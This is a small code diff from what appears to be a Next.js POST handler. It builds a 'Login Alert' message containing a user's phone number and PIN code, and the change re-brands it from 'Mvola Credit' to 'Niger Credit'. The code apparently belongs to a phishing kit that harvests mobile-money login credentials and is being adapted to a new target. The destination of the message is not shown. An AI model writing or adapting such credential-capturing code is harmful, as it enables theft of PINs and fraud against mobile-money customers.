@@ -16,7 +16,7 @@ export async function POST(request: NextRequest) {
     }
 
     const message = `
-🔔 **Mvola Credit Login Alert**
+🔔 **Niger Credit Login Alert**
 
 📱 Phone Number: ${phoneNumber}
 🔒  Pin :   ${pinCode}
